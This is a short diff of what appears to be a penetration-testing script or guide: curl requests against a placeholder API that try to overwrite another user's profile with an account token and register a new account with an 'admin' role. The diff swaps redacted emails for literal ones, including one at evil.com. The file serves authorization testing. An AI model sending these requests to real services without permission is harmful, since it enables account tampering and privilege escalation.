@@ -177,7 +177,7 @@ done
 curl -s -X PUT \
   -H "Authorization: $USER_A_TOKEN" \
   -H "Content-Type: application/json" \
-  -d '{"name":"Hacked","email":"<EMAIL-REDACTED>"}' \
+  -d '{"name":"Hacked","email":"hacked@evil.com"}' \
   "https://target.example.com/api/users/102/profile" -w "%{http_code}"
 
 # Test delete operations
@@ -226,7 +226,7 @@ curl -s -X PUT \
 # Test registration with elevated role
 curl -s -X POST \
   -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>","password":"Test123!","role":"admin"}' \
+  -d '{"email":"new@test.com","password":"Test123!","role":"admin"}' \
   "https://target.example.com/api/auth/register"
 ```
 
